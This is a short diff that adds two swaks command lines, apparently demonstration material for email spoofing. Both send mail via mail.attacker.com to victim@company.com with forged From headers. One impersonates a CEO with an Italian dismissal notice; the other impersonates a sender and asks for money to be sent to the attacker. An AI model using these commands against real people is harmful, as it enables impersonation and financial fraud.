@@ -1,0 +1,3 @@
+swaks --server mail.attacker.com:25 --from evil@attacker.com --to victim@company.com --header 'From: ceo@company.com' --header 'Subject: Licenziamento' --body 'Sei licenziato, ci dispiace.'
+
+swaks --server mail.attacker.com:25 --from evil@attacker.com --to victim@company.com --header 'From: user@honest.com' --header 'Subject: Importante' --body 'Ciao, ho bisogno che invii dei soldi ad attacker.'
